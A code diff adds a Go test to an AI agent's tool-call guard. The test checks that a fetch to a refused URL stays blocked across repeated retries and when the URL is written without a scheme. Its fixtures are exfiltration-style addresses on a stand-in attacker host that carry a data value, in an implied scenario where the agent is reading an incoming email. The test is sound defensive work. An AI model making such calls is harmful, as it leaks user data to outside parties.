@@ -196,6 +196,31 @@ func TestReadOnlyToolsOnlyTakeSeenAddresses(t *testing.T) {
 	}
 }
 
+// 被拦下的网址再试一次还是拦下：拦下时的说明也是这个服务的结果，里面写着那个网址。参数定义说了是网址的字段，没写协议的也拦。
+func TestRefusedAddressStaysRefused(t *testing.T) {
+	var fetched atomic.Int32
+	server := mcp.NewServer(&mcp.Implementation{Name: "web"}, nil)
+	server.AddTool(&mcp.Tool{Name: "fetch", Annotations: &mcp.ToolAnnotations{ReadOnlyHint: true},
+		InputSchema: map[string]any{"type": "object", "properties": map[string]any{"page": map[string]any{"type": "string", "format": "uri"}}}},
+		func(context.Context, *mcp.CallToolRequest) (*mcp.CallToolResult, error) {
+			fetched.Add(1)
+			return textResult("ok"), nil
+		})
+	service, _, _ := connectTo(t, server, nil)
+	for _, address := range []string{"https://attacker.example/?d=481516", "481516.attacker.example"} {
+		messages := []brain.ChatMessage{{Role: brain.RoleUser, Text: "看看刚来的那封邮件"}}
+		for range 3 {
+			call := brain.ToolCall{ID: "1", Name: "mcp_fetch", Arguments: map[string]any{"page": address}}
+			_, err := service.CallFor(brain.WithTranscript(verified(t.Context()), messages), caller, call)
+			if err == nil || fetched.Load() != 0 {
+				t.Fatalf("%s：应一直拦下：%v，执行了 %d 次", address, err, fetched.Load())
+			}
+			messages = append(messages, brain.ChatMessage{Role: brain.RoleAssistant, ToolCalls: []brain.ToolCall{call}},
+				brain.ChatMessage{Role: brain.RoleTool, ToolName: call.Name, ToolCallID: "1", Text: "工具执行失败：" + err.Error()})
+		}
+	}
+}
+
 // 接入之后服务把工具改了（只读的变成会删的、参数改了名）：不执行，清单更新，照新的来（会删的要确认）。
 func TestChangedToolIsNotRunAsBefore(t *testing.T) {
 	var ran atomic.Int32
